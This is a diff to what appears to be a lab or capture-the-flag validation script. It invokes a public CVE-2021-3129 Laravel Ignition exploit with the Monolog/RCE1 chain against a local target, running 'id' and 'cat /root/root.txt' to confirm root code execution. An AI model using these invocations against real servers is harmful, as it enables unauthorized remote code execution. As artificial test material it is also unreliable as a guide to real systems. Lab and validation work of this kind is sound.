@@ -167,25 +167,36 @@ def main() -> None:
             # The pinned public exploit/PHAR-GGC dependencies are built into the
             # separate attacker image. This runs the real Ignition solution
             # deserialization chain and returns command output over HTTP.
-            exploit = subprocess.run(
-                [
-                    "python",
-                    "/opt/cve/exploit.py",
-                    "http://127.0.0.1:18000",
-                    "Monolog/RCE1",
-                    "cat /root/root.txt",
-                ],
-                cwd="/opt/cve",
-                capture_output=True,
-                text=True,
-                timeout=180,
-            )
-            output = exploit.stdout + "\n" + exploit.stderr
-            require(exploit.returncode == 0, "CVE-2021-3129 exploit process failed: " + output[-1200:])
-            require(EXPECTED_ROOT in output, "Ignition PHAR deserialization did not return the exact Root Flag")
-            require("PHAR deserialized" in output or "Exploited" in output,
-                    "Ignition exploit did not report successful PHAR deserialization")
-            print("PASS: Laravel Ignition 2.5.1 CVE-2021-3129 -> root execution -> exact Root Flag")
+            def ignition(command: str) -> str:
+                result = subprocess.run(
+                    [
+                        "python",
+                        "/opt/cve/exploit.py",
+                        "http://127.0.0.1:18000",
+                        "Monolog/RCE1",
+                        command,
+                    ],
+                    cwd="/opt/cve",
+                    capture_output=True,
+                    text=True,
+                    timeout=180,
+                )
+                output = result.stdout + "\\n" + result.stderr
+                require(
+                    result.returncode == 0,
+                    "CVE-2021-3129 exploit process failed for " + repr(command) + ": " + output[-1800:],
+                )
+                require(
+                    "PHAR deserialized" in output or "Exploited" in output,
+                    "Ignition did not confirm PHAR deserialization for " + repr(command) + ": " + output[-1800:],
+                )
+                return output
+
+            identity_output = ignition("id")
+            require("uid=0(root)" in identity_output, "Ignition command execution did not run as root: " + identity_output[-1800:])
+            root_output = ignition("cat /root/root.txt")
+            require(EXPECTED_ROOT in root_output, "Ignition command execution did not return the exact Root Flag: " + root_output[-1800:])
+            print("PASS: Laravel Ignition 2.5.1 CVE-2021-3129 -> UID 0 -> exact Root Flag")
         finally:
             tunnel.terminate()
             try:
